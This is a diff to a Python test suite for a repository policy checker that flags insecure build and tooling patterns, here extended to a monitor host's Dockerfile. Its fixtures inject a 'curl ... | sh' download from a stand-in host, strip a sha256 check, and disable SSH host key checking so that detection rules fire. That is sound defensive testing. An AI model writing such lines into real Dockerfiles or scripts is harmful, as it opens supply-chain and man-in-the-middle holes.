@@ -34,7 +34,9 @@ FILES = ["docker/Dockerfile", "Makefile", "rust-toolchain.toml", "Cargo.toml", "
          "tools/host-setup", "tools/monitorhost", "tools/rebuild", "tools/sigsum-monitor", "tools/keyhost-docker",
          "docker/Makefile",
          # P49: the pre-M11 tag list and its signature.
-         "docs/kozane-release-tags-pre-m11.txt", "docs/kozane-release-tags-pre-m11.txt.sig"]
+         "docs/kozane-release-tags-pre-m11.txt", "docs/kozane-release-tags-pre-m11.txt.sig",
+         # P1, P2, P50: the monitor host's Dockerfile.
+         "docker/Dockerfile.monitor"]
 # P35, P36: the SDK files the rules read, copied into each tree's sdk/.
 SDK = pathlib.Path(os.environ.get("MICROKIT_SDK", "/nonexistent-sdk"))
 SDK_FILES = ["kozane-virt.dtb", "board/kozane_virt_aarch64_el1/release/address_space_constants.json"]
@@ -165,6 +167,7 @@ def resign_tag_list(t: pathlib.Path, namespace: str = "kozane-tags"):
 HOST_UNIT = "docs/operations/host.md"
 TAG_LIST = "docs/kozane-release-tags-pre-m11.txt"
 MONITOR = "tools/sigsum-monitor"
+MONITOR_DOCKERFILE = "docker/Dockerfile.monitor"
 MONITORHOST = "tools/monitorhost"
 REBUILD = "tools/rebuild"
 CPU = "crates/cpu/src/lib.rs"
@@ -200,6 +203,12 @@ CASES = [
     ("P2 download piped to shell", {"P2", "P47"},
      lambda t: edit(t / "docker/Dockerfile", "WORKDIR /work",
                     "RUN curl -sSf https://example.invalid/x.sh | sh; \\\n    sha256sum -c /dev/null\nWORKDIR /work")),
+    # P1, P2 over the monitor host's Dockerfile (not frozen: no P47).
+    ("P1 download without hash check in Dockerfile.monitor", {"P1"},
+     lambda t: edit(t / MONITOR_DOCKERFILE, 'echo "$GO_SHA256  /tmp/go.tar.gz" | sha256sum -c -; \\\n', "")),
+    ("P2 download piped to shell in Dockerfile.monitor", {"P2"},
+     lambda t: edit(t / MONITOR_DOCKERFILE, "COPY . /src\n",
+                    "RUN curl -sSf https://example.invalid/x.sh | sh; \\\n    sha256sum -c /dev/null\nCOPY . /src\n")),
     ("P3 git dep without rev", {"P3"},
      lambda t: edit(t / "Cargo.toml", 'rev = "86a0dbf4f53e6766734331c5df61851489ed38a1", default-features', "default-features")),
     ("P3 git dep with branch", {"P3"},
@@ -1279,11 +1288,29 @@ CASES = [
     ("P47 a limit changed", {"P47"}, lambda t: append(t / "crates/limits/src/lib.rs", "\n// changed\n")),
     ("P47 a file added to crates/limits", {"P47"}, lambda t: write(t / "crates/limits/src/more.rs", "// new\n")),
     ("P47 crates/limits without its tests", {"P47"}, lambda t: (t / "crates/limits/src/tests.rs").unlink()),
+    ("P47 crates/limits gone from the real tree", {"P16", "P47"}, lambda t: shutil.rmtree(t / "crates/limits")),
+    ("P47 synthetic crates with a second crate and no crates/limits", {"P47"},
+     lambda t: (synthetic_crates(t), write(t / "crates/other/Cargo.toml", '[package]\nname = "other"\nversion = "0.1.0"\n'),
+                write(t / "crates/other/src/lib.rs", "pub fn g() {}\n")), ENFORCE),
     ("P47 the Dockerfile changed", {"P47"}, lambda t: append(t / "docker/Dockerfile", "\n# changed\n")),
     ("P47 .cargo/config.toml changed", {"P47"}, lambda t: append(t / ".cargo/config.toml", "\n# changed\n")),
     ("P47 rust-toolchain.toml changed", {"P47"}, lambda t: append(t / "rust-toolchain.toml", "\n# changed\n")),
     ("allow a file added beside the frozen Dockerfile", set(),
-     lambda t: write(t / "docker/Dockerfile.monitor", "FROM scratch\n")),
+     lambda t: write(t / "docker/Dockerfile.extra", "FROM scratch\n")),
+    # P50 (M11 plan P6, D7): the monitor host's sigsum-go is the dev image's.
+    ("P50 Dockerfile.monitor's sigsum-go archive hash drifted", {"P50"},
+     lambda t: edit(t / MONITOR_DOCKERFILE, "ARG SIGSUM_SHA256=22c4415f", "ARG SIGSUM_SHA256=33c4415f")),
+    ("P50 Dockerfile.monitor's sigsum-go version drifted", {"P50"},
+     lambda t: edit(t / MONITOR_DOCKERFILE, "ARG SIGSUM_VERSION=v1.0.0\n", "ARG SIGSUM_VERSION=v1.0.1\n")),
+    ("P50 the monitor accepts another sigsum-go version", {"P50"},
+     lambda t: edit(t / MONITOR, 'SIGSUM_GO_VERSION = "v1.0.0"\n', 'SIGSUM_GO_VERSION = "v1.0.1"\n')),
+    ("P50 Dockerfile.monitor's sigsum-go version given twice", {"P50"},
+     lambda t: edit(t / MONITOR_DOCKERFILE, "ARG SIGSUM_VERSION=v1.0.0\n",
+                    "ARG SIGSUM_VERSION=v1.0.0\nARG SIGSUM_VERSION=v1.0.1\n")),
+    ("P50 Dockerfile.monitor missing", {"P50"}, lambda t: (t / MONITOR_DOCKERFILE).unlink()),
+    ("allow Dockerfile.monitor's sigsum ARGs with a comment and spacing around them", set(),
+     lambda t: edit(t / MONITOR_DOCKERFILE, "ARG SIGSUM_VERSION=v1.0.0\n",
+                    "# the dev image's\n  ARG SIGSUM_VERSION=v1.0.0  \n")),
     # P48 (M11 plan, Forbidden patterns; T49): one hit and one near miss each.
     ("P48 StrictHostKeyChecking=no in a tool", {"P48"},
      lambda t: write(t / "tools/ship-probe", "ssh -o StrictHostKeyChecking=no host true\n")),
